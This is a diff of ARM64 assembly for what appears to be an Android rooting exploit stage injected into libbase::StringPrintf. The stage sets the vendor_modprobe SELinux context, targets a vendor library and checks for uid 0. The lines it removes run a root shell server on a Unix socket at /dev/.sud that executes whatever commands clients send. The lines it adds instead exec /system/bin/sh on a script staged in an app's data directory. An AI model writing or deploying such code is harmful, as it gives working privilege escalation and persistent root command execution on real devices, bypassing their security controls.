@@ -8,9 +8,10 @@
     .global libbase_hzh4_ko_target_off
     .data
 
-/* Compact HZH4 stage for libbase::StringPrintf. The daemon-ready marker is
- * only a transport signal; Java must still execute id -u and receive exactly
- * 0. Diagnostic dfws and inserr state is retained; cosmetic markers are not. */
+/* Compact HZH4 stage for libbase::StringPrintf. After the trusted loader
+ * exits, the worker creates dfEX and execs /system/bin/sh with the staged
+ * FIFO script. Neither marker nor exec proves root: Java must receive exact
+ * id -u = 0 through that external channel before native restoration. */
 .Lhzh4_stage_data:
 libbase_hzh4_data:
 mutex_file:       .asciz "/dev/df"
@@ -19,11 +20,9 @@ selinux_ctx:      .asciz "u:r:vendor_modprobe:s0"
 selinux_ctx_end:
 attr_exec:        .asciz "/proc/self/attr/exec"
 err_file:         .asciz "/data/local/tmp/inserr"
-mk_m0:            .asciz "/dev/dfm0"
-sudsock_path:     .asciz "/dev/.sud"
+exec_marker:      .asciz "/dev/dfEX"
 sh_path:          .asciz "/system/bin/sh"
-mk_ws:            .asciz "/dev/dfws"
-dash_c:           .asciz "-c"
+daemon_path:      .asciz "/data/user_de/0/br.org.galaxyrootexplore/f"
 ko_target:
     .ascii "/vendor/lib64/libstagefright_flacdec.so\0"
     .skip 8, 0
@@ -89,7 +88,7 @@ hk_ok:
     add sp, sp, 16
     cbnz w0, return
 
-    /* Worker: load the bootstrap first, then serve one root shell per client. */
+    /* Worker: wait for the trusted bootstrap, then permanently leave libbase. */
     sub sp, sp, 192
     mov x0, #SIGCHLD
     mov x1, xzr
@@ -109,119 +108,30 @@ hk_ok:
     ldr w1, [sp, 20]
     cbnz w1, worker_cleanup
 
-    mov x0, xzr
-    mov x8, #166
-    svc 0
-    mov x0, #1
-    movl x1, (1|0x80000)
-    mov x2, xzr
-    mov x8, #SYS_socket
-    svc 0
-    cmp w0, #0
-    blt worker_cleanup
-    mov x19, x0
-    mov w9, #1
-    strh w9, [sp, 64]
-    adr x9, sudsock_path
-    add x10, sp, #66
-    mov x11, xzr
-sv_path:
-    ldrb w12, [x9, x11]
-    strb w12, [x10, x11]
-    add x11, x11, #1
-    cbnz w12, sv_path
-    mov x0, x19
-    add x1, sp, #64
-    mov x2, #110
-    mov x8, #SYS_bind
-    svc 0
-    cmp w0, #0
-    blt worker_cleanup
-    mov x0, x19
-    mov x1, #4
-    mov x8, #SYS_listen
-    svc 0
-    cmp w0, #0
-    blt worker_cleanup
-
+    /* Leave libbase before publishing any root service. The same worker
+     * execs the trusted system interpreter, so no stage-resident command
+     * loop remains to be restored under. */
     mov x0, -100
-    adr x1, mk_m0
+    adr x1, exec_marker
     movl x2, (O_WRONLY|O_CREAT|O_CLOEXEC)
     mov x3, #0420
     mov x8, #SYS_openat
     svc 0
-sv_accept:
-    mov x0, x19
-    mov x1, xzr
-    mov x2, xzr
-    mov x8, #SYS_accept
-    svc 0
     cmp w0, #0
-    blt sv_accept
-    str x0, [sp, 24]
-    ldr x0, [sp, 24]
-    add x1, sp, #80
-    mov x2, #96
-    mov x8, #SYS_read
-    svc 0
-    cmp w0, #1
-    blt sv_close
-    add x9, sp, #80
-    strb wzr, [x9, w0, sxtw]
+    blt worker_cleanup
 
-    /* vfork is limited to the child that immediately execs /system/bin/sh. */
-    mov x0, #(SIGCHLD|0x100|0x4000)
-    mov x1, xzr
-    mov x2, xzr
-    mov x3, xzr
-    mov x8, #SYS_clone
-    svc 0
-    cbz w0, sv_child
-    blt sv_clonefail
-    ldr x0, [sp, 24]
-    mov x8, #SYS_close
-    svc 0
-    movn x0, #0
-    add x1, sp, 20
-    mov x2, xzr
-    mov x3, xzr
-    mov x8, #SYS_wait4
-    svc 0
-    b sv_wstat
-sv_clonefail:
-    str w0, [sp, 20]
-sv_wstat:
-    mov x0, -100
-    adr x1, mk_ws
-    movl x2, (O_WRONLY|O_CREAT|O_CLOEXEC)
-    mov x3, #0444
-    mov x8, #SYS_openat
-    svc 0
-    add x1, sp, #20
-    mov x2, #4
-    mov x8, #SYS_write
-    svc 0
-    b sv_accept
-sv_close:
-    ldr x0, [sp, 24]
-    mov x8, #SYS_close
-    svc 0
-    b sv_accept
-sv_child:
     adr x0, sh_path
     str x0, [sp, 0]
-    adr x0, dash_c
+    adr x0, daemon_path
     str x0, [sp, 8]
-    add x0, sp, #80
-    str x0, [sp, 16]
-    str xzr, [sp, 24]
+    str xzr, [sp, 16]
     mov x1, sp
     adr x0, sh_path
     mov x2, xzr
     mov x8, #SYS_execve
     svc 0
     mov x0, #127
-    mov x8, #94
+    mov x8, #SYS_exit
     svc 0
 worker_cleanup:
     b myexit
